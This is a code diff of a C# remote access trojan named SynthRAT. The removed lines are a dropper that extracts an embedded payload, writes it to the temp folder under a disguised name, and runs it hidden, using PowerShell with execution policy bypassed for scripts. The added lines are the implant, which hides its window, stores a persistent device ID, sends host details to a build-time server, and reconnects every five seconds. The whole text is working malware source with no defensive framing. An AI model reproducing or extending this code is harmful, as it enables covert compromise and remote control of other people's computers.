@@ -1,67 +1,122 @@
-// SynthRAT/windows/stub/Program.cs
+// SynthRAT/windows/payload/Program.cs
 using System;
-using System.Diagnostics;
 using System.IO;
-using System.Linq;
+using System.Threading;
+using System.Threading.Tasks;
 
-namespace SynthRAT.Stub
+namespace SynthRAT.Payload
 {
     internal static class Program
     {
-        private static readonly byte[] Magic = System.Text.Encoding.ASCII.GetBytes("SYNTHRAT_EMBED_V1");
+        private const string Host = BuildProps.ServerHost;
+        private const int    Port = BuildProps.ServerPort;
 
-        private static int Main(string[] args)
+        // ── Persistent device ID ─────────────────────────────────────────
+        private static string GetOrCreateDeviceId()
         {
             try
             {
-                // 1. Read our own bytes
-                var self = File.ReadAllBytes(Environment.ProcessPath!);
-                // 2. Find the last occurrence of Magic (the trailer)
-                int trailer = LastIndexOf(self, Magic);
-                if (trailer < Magic.Length) return 1;
-                // 3. Length sits 8 bytes before the trailer
-                long len = BitConverter.ToInt64(self, trailer - 8);
-                if (len <= 0 || len > 200L * 1024 * 1024) return 1;
-                // 4. Payload starts at trailer - 8 - len
-                int start = (int)(trailer - 8 - len);
-                if (start < 0) return 1;
-                var payload = new byte[len];
-                Array.Copy(self, start, payload, 0, len);
-
-                // 5. Decide extension by sniffing the first 2 bytes
-                string ext = "bin";
-                if (payload.Length > 2 && payload[0] == 'M' && payload[1] == 'Z') ext = "exe";
-                else if (payload.Length > 2 && payload[0] == '#' && payload[1] == '!') ext = "sh";
-                else if (payload.Length > 2 && payload[0] == 'P' && payload[1] == 'K') ext = "zip";
-                // ...else default to ps1 if printable text
-
-                // 6. Write to %TEMP% and run hidden
-                var tmp = Path.Combine(Path.GetTempPath(), "svc_" + Guid.NewGuid().ToString("N").Substring(0, 8) + "." + ext);
-                File.WriteAllBytes(tmp, payload);
-
-                var psi = new ProcessStartInfo
+                var dir = Path.Combine(
+                    Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData),
+                    "SynthRAT");
+                Directory.CreateDirectory(dir);
+                var path = Path.Combine(dir, "device_id.txt");
+                if (File.Exists(path))
                 {
-                    FileName = ext == "exe" ? tmp : (ext == "ps1" ? "powershell.exe" : "cmd.exe"),
-                    Arguments = ext == "exe" ? "" : (ext == "ps1" ? $"-NoProfile -ExecutionPolicy Bypass -File \"{tmp}\"" : $"/c \"{tmp}\""),
-                    UseShellExecute = false,
-                    CreateNoWindow = true,
-                    WindowStyle = ProcessWindowStyle.Hidden,
-                };
-                Process.Start(psi);
+                    var existing = File.ReadAllText(path).Trim();
+                    if (!string.IsNullOrEmpty(existing)) return existing;
+                }
+                var id = Guid.NewGuid().ToString();
+                File.WriteAllText(path, id);
+                return id;
             }
-            catch { /* swallow */ }
-            return 0;
+            catch
+            {
+                return Guid.NewGuid().ToString();
+            }
         }
 
-        private static int LastIndexOf(byte[] haystack, byte[] needle)
+        // ── Main ─────────────────────────────────────────────────────────
+        private static async Task<int> Main(string[] args)
         {
-            for (int i = haystack.Length - needle.Length; i >= 0; i--)
+            // Single-instance guard
+            using var mutex = new Mutex(true, "Global\\SynthRAT_Payload", out bool isFirst);
+            if (!isFirst) return 0;
+
+            var deviceId = GetOrCreateDeviceId();
+
+            // Hide from console even if launched from cmd (WinExe already hides,
+            // but this also handles a console-subsystem launch)
+            try { Native.HideConsole(); } catch { }
+
+            using var cts = new CancellationTokenSource();
+
+            // Install graceful shutdown handlers
+            Console.CancelKeyPress += (_, e) =>
             {
-                bool ok = true;
-                for (int j = 0; j < needle.Length; j++) if (haystack[i + j] != needle[j]) { ok = false; break; }
-                if (ok) return i;
+                e.Cancel = true;
+                cts.Cancel();
+            };
+
+            while (!cts.IsCancellationRequested)
+            {
+                try
+                {
+                    using var client = new ProtocolClient(Host, Port);
+                    await client.ConnectAsync(cts.Token);
+                    await client.SendAsync(
+                        $"DEVICE|{deviceId}|Windows|{Environment.MachineName}|{Environment.OSVersion.VersionString}|0");
+                    await client.RunAsync(cts.Token);
+                }
+                catch (OperationCanceledException)
+                {
+                    break;
+                }
+                catch (Exception)
+                {
+                    // Connection failed or dropped — retry
+                }
+
+                if (cts.IsCancellationRequested) break;
+
+                // Fast retry — 5s instead of 30-60s. That way, the phone
+                // connecting shortly after the relay comes back will see
+                // the payload within seconds, not minutes.
+                try
+                {
+                    await Task.Delay(TimeSpan.FromSeconds(5), cts.Token);
+                }
+                catch (OperationCanceledException)
+                {
+                    break;
+                }
             }
-            return -1;
+
+            return 0;
+        }
+    }
+
+    /// <summary>
+    /// Small Win32 helper to hide the console window. The EXE is already
+    /// a WinExe (no console) but this also handles the case where it's
+    /// launched from a script.
+    /// </summary>
+    internal static class Native
+    {
+        [System.Runtime.InteropServices.DllImport("kernel32.dll")]
+        private static extern IntPtr GetConsoleWindow();
+
+        [System.Runtime.InteropServices.DllImport("user32.dll")]
+        private static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);
+
+        public static void HideConsole()
+        {
+            try
+            {
+                var h = GetConsoleWindow();
+                if (h != IntPtr.Zero) ShowWindow(h, 0); // SW_HIDE
+            }
+            catch { }
         }
     }
 }
